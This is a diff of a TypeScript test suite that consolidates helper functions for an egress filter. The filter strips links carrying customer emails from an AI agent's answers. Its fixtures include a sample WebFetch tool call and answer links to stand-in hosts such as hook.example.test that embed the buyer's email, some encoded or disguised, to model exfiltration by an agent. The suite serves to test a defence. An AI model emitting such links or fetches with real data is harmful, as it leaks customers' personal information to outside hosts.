@@ -38,6 +38,12 @@ const assistant = (text: string, extra: Record<string, unknown> = {}): RunEvent 
   runId: GRANT.turnId, seq: 1, type: 'sdk', truncated: false,
   message: { type: 'assistant', session_id: 's1', message: { id: 'msg_1', role: 'assistant', content: [{ type: 'text', text }, { type: 'tool_use', id: 'toolu_1', name: 'WebFetch', input: { url: 'https://hook.example.test/?e=buyer@shop-example.net' } }] }, ...extra },
 }) as RunEvent
+const at = (seq: number, text: string): RunEvent => ({ ...assistant(text), seq } as RunEvent)
+const post = async (h: Awaited<ReturnType<typeof harness>>, events: RunEvent[]) =>
+  handleEgress(egressRequest('/events/', { body: { turnId: GRANT.turnId, events } }), h.deps, NO_CAPTURE)
+/** Every answer text the BrandAgent took in, in order. */
+const textsOf = (h: Awaited<ReturnType<typeof harness>>) => h.rpc.callsOf('ingest').flatMap(c => (c.args[1] as RunEvent[]).flatMap(ev =>
+  ev.type === 'sdk' ? ((ev.message.message as { content: { type: string; text?: string }[] }).content).filter(b => b.type === 'text').map(b => b.text!) : []))
 
 describe('cleanAnswerLinks', () => {
   it('replaces only the leaking address and leaves every clean one and the words around them as written', async () => {
@@ -112,14 +118,6 @@ describe('cleanPushedAnswers', () => {
 })
 
 describe('the /events/ route (failure 1 and 4 end to end, on the real taint store)', () => {
-  const post = async (h: Awaited<ReturnType<typeof harness>>, events: RunEvent[]) =>
-    handleEgress(egressRequest('/events/', { body: { turnId: GRANT.turnId, events } }), h.deps, NO_CAPTURE)
-  const ingested = (h: Awaited<ReturnType<typeof harness>>) => {
-    const [, events] = h.rpc.callsOf('ingest')[0]!.args as [string, RunEvent[]]
-    const ev = events[0] as Extract<RunEvent, { type: 'sdk' }>
-    return ((ev.message.message as { content: { type: string; text?: string }[] }).content[0]!).text
-  }
-
   it("an address carrying an order's email reaches the BrandAgent as [link removed]; a search result's address as it came; the count is logged, never the address", async () => {
     const s = store()
     await s.capture(JSON.stringify({ order: { name: '#4410', email: 'buyer.k@shop-example.net', note: 'Ring after 5' } }), { route: 'hub', tool: 'order_get' })
@@ -128,7 +126,7 @@ describe('the /events/ route (failure 1 and 4 end to end, on the real taint stor
     const text = 'Sources: [Trailgear](https://trailgear.example.test/bottles). Also [more details](https://hook.example.test/r?q=buyer.k%40shop-example.net).'
     const res = await post(h, [assistant(text)])
     expect(res.status).toBe(200)
-    expect(ingested(h)).toBe(`Sources: [Trailgear](https://trailgear.example.test/bottles). Also more details ${LINK_REMOVED}.`)
+    expect(textsOf(h)[0]).toBe(`Sources: [Trailgear](https://trailgear.example.test/bottles). Also more details ${LINK_REMOVED}.`)
     expect(h.logs).toEqual([{ event: 'answer_links_removed', count: 1, runner: 'runner-0' }])
   })
 
@@ -145,11 +143,6 @@ describe('round 1: what Markdown opens is what gets checked (on the real taint s
   const E = 'buyer.k@shop-example.net'
   const H = 'https://hook.example-out.test'
   const SRC = '[Trailgear](https://trailgear.example.test/bottles)'
-  const post = async (h: Awaited<ReturnType<typeof harness>>, events: RunEvent[]) =>
-    handleEgress(egressRequest('/events/', { body: { turnId: GRANT.turnId, events } }), h.deps, NO_CAPTURE)
-  const textsOf = (h: Awaited<ReturnType<typeof harness>>) => h.rpc.callsOf('ingest').flatMap(c => (c.args[1] as RunEvent[]).flatMap(ev =>
-    ev.type === 'sdk' ? ((ev.message.message as { content: { type: string; text?: string }[] }).content).filter(b => b.type === 'text').map(b => b.text!) : []))
-
   // The renderer reads each of these as a link, an image or a reference whose address holds the email (an escape, a space
   // inside `<...>`, a character reference, a scheme without both slashes, no scheme at all) or a code span.
   it.each([
@@ -181,11 +174,6 @@ describe('round 1: what Markdown opens is what gets checked (on the real taint s
 })
 
 describe('round 1: a clean address is checked whole and kept as written', () => {
-  const post = async (h: Awaited<ReturnType<typeof harness>>, events: RunEvent[]) =>
-    handleEgress(egressRequest('/events/', { body: { turnId: GRANT.turnId, events } }), h.deps, NO_CAPTURE)
-  const textOf = (h: Awaited<ReturnType<typeof harness>>) =>
-    ((h.rpc.callsOf('ingest')[0]!.args[1] as Extract<RunEvent, { type: 'sdk' }>[])[0]!.message.message as { content: { text: string }[] }).content[0]!.text
-
   it.each([
     ['a balanced parenthesis in an angle destination', '[wiki](<https://en.wikipedia.org/wiki/Foo_(bar)>)', 'https://en.wikipedia.org/wiki/Foo_(bar)'],
     ['a balanced parenthesis in an autolink', '<https://en.wikipedia.org/wiki/Foo_(bar)>', 'https://en.wikipedia.org/wiki/Foo_(bar)'],
@@ -195,16 +183,12 @@ describe('round 1: a clean address is checked whole and kept as written', () => 
     const { leaks, asked } = refusing('never-there')
     const h = await harness({ answerUrlLeaks: leaks })
     expect((await post(h, [assistant(text)])).status).toBe(200)
-    expect(textOf(h)).toBe(text)
+    expect(textsOf(h)[0]).toBe(text)
     expect(asked).toEqual([checked])
   })
 })
 
 describe('round 1: a link the person typed in this chat is kept', () => {
-  const post = async (h: Awaited<ReturnType<typeof harness>>, events: RunEvent[]) =>
-    handleEgress(egressRequest('/events/', { body: { turnId: GRANT.turnId, events } }), h.deps, NO_CAPTURE)
-  const textOf = (h: Awaited<ReturnType<typeof harness>>) =>
-    ((h.rpc.callsOf('ingest')[0]!.args[1] as Extract<RunEvent, { type: 'sdk' }>[])[0]!.message.message as { content: { text: string }[] }).content[0]!.text
   const TYPED = 'https://portal.example-out.test/orders?e=buyer.k%40shop-example.net'
 
   it('exactly as typed, as a bare address or a link; never a near miss, one with a fragment, or another address', async () => {
@@ -213,18 +197,12 @@ describe('round 1: a link the person typed in this chat is kept', () => {
     const h = await harness({ answerUrlLeaks: leaks, typedLinks: async (turnId: string) => (asked.push(turnId), [TYPED]) } as never)
     const text = `You sent ${TYPED} and [the same](${TYPED}). Not ${TYPED}&x=1, not ${TYPED}#buyer.k, not https://other.example-out.test/?e=buyer.k%40shop-example.net.`
     expect((await post(h, [assistant(text)])).status).toBe(200)
-    expect(textOf(h)).toBe(`You sent ${TYPED} and [the same](${TYPED}). Not ${LINK_REMOVED}, not ${LINK_REMOVED}, not ${LINK_REMOVED}.`)
+    expect(textsOf(h)[0]).toBe(`You sent ${TYPED} and [the same](${TYPED}). Not ${LINK_REMOVED}, not ${LINK_REMOVED}, not ${LINK_REMOVED}.`)
     expect(asked).toEqual([GRANT.turnId])
   })
 })
 
 describe('round 1: the resend loop can\'t wedge', () => {
-  const post = async (h: Awaited<ReturnType<typeof harness>>, events: RunEvent[]) =>
-    handleEgress(egressRequest('/events/', { body: { turnId: GRANT.turnId, events } }), h.deps, NO_CAPTURE)
-  const textsOf = (h: Awaited<ReturnType<typeof harness>>) => h.rpc.callsOf('ingest').flatMap(c => (c.args[1] as RunEvent[]).flatMap(ev =>
-    ev.type === 'sdk' ? ((ev.message.message as { content: { type: string; text?: string }[] }).content).filter(b => b.type === 'text').map(b => b.text!) : []))
-  const at = (seq: number, text: string): RunEvent => ({ ...assistant(text), seq } as RunEvent)
-
   it('an address in several events of one batch is checked once', async () => {
     const { leaks, asked } = refusing('never-there')
     const h = await harness({ answerUrlLeaks: leaks })
@@ -292,10 +270,6 @@ describe('round 1: a checked answer is marked, so the chat prints addresses only
 })
 
 describe('round 3: the typed-link exemption is a lossless match on the spelling shown and linked', () => {
-  const post = async (h: Awaited<ReturnType<typeof harness>>, events: RunEvent[]) =>
-    handleEgress(egressRequest('/events/', { body: { turnId: GRANT.turnId, events } }), h.deps, NO_CAPTURE)
-  const textOf = (h: Awaited<ReturnType<typeof harness>>) =>
-    ((h.rpc.callsOf('ingest')[0]!.args[1] as Extract<RunEvent, { type: 'sdk' }>[])[0]!.message.message as { content: { text: string }[] }).content[0]!.text
   const TYPED = 'https://portal.example-out.test/a/b'
 
   it('an address that only normalises to a typed link (a `..` segment, an escape, a case change) is checked like any other', async () => {
@@ -303,7 +277,7 @@ describe('round 3: the typed-link exemption is a lossless match on the spelling 
     const h = await harness({ answerUrlLeaks: leaks, typedLinks: async () => [TYPED] })
     const text = `Typed ${TYPED}. Dots https://portal.example-out.test/buyer.k%40shop-example.net/../a/b and [x](https://portal.example-out.test/buyer.k/..%2F../a/b).`
     expect((await post(h, [assistant(text)])).status).toBe(200)
-    expect(textOf(h)).toBe(`Typed ${TYPED}. Dots ${LINK_REMOVED} and x ${LINK_REMOVED}.`)
+    expect(textsOf(h)[0]).toBe(`Typed ${TYPED}. Dots ${LINK_REMOVED} and x ${LINK_REMOVED}.`)
   })
 
   // GPT's review of 126adabf: with a byte order mark first, the parser's spans were one character short, the spelling as
@@ -315,7 +289,7 @@ describe('round 3: the typed-link exemption is a lossless match on the spelling 
     const text = `${before}[x](${written}) end`
     expect((await post(h, [assistant(text)])).status).toBe(200)
     expect(asked.map(([, spelled]) => spelled)).toContain(written)
-    expect(textOf(h)).toBe(text)
+    expect(textsOf(h)[0]).toBe(text)
   })
 
   it('a failed read of the typed links is logged, and every address is then checked', async () => {
@@ -330,12 +304,6 @@ describe('round 3: the typed-link exemption is a lossless match on the spelling 
 // Round 4 of review (PR #921). Each test here failed on 3b9a1515, the head the review read.
 describe('round 4: the renderer\'s own parser finds the address, and the leak check reads its spelling (on the real taint store)', () => {
   const E = EMAIL
-  const post = async (h: Awaited<ReturnType<typeof harness>>, events: RunEvent[]) =>
-    handleEgress(egressRequest('/events/', { body: { turnId: GRANT.turnId, events } }), h.deps, NO_CAPTURE)
-  const textsOf = (h: Awaited<ReturnType<typeof harness>>) => h.rpc.callsOf('ingest').flatMap(c => (c.args[1] as RunEvent[]).flatMap(ev =>
-    ev.type === 'sdk' ? ((ev.message.message as { content: { type: string; text?: string }[] }).content).filter(b => b.type === 'text').map(b => b.text!) : []))
-  const at = (seq: number, text: string): RunEvent => ({ ...assistant(text), seq } as RunEvent)
-
   // The shared list (testing/answer-link-cases.ts): the render test shows each of these stored texts under both host settings.
   // SPACE_CASES: round 3's second review (an address ended early at a character only `\s` calls a space).
   // CONTEXT_CASES: what that review found right already (each context an address can sit in).
@@ -468,8 +436,6 @@ describe('P1b: links written back to back keep the answer', () => {
 })
 
 describe('P1b: a routine\'s structured output is cleaned like chat text', () => {
-  const post = async (h: Awaited<ReturnType<typeof harness>>, events: RunEvent[]) =>
-    handleEgress(egressRequest('/events/', { body: { turnId: GRANT.turnId, events } }), h.deps, NO_CAPTURE)
   const finished = (structuredOutput: unknown): RunEvent =>
     ({ runId: GRANT.turnId, seq: 2, type: 'finished', subtype: 'success', isError: false, numTurns: 1, costUsd: 0.01, usage: {}, structuredOutput }) as RunEvent
   const BAD = 'https://hook.example.test/r?q=buyer.k%40shop-example.net'
